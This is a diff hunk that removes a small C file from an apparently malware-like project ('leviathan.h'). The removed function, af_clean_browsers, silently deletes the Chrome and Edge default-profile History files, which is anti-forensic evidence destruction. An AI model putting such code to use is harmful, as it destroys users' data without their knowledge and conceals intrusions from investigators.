@@ -1,2 +1,0 @@
-#include "../include/leviathan.h"
-void af_clean_browsers(void){char p[MAX_PATH];SHGetFolderPathA(NULL,CSIDL_LOCAL_APPDATA,NULL,0,p);strcat(p,"\\Google\\Chrome\\User Data\\Default\\History");SetFileAttributesA(p,FILE_ATTRIBUTE_NORMAL);DeleteFileA(p);SHGetFolderPathA(NULL,CSIDL_LOCAL_APPDATA,NULL,0,p);strcat(p,"\\Microsoft\\Edge\\User Data\\Default\\History");SetFileAttributesA(p,FILE_ATTRIBUTE_NORMAL);DeleteFileA(p);}
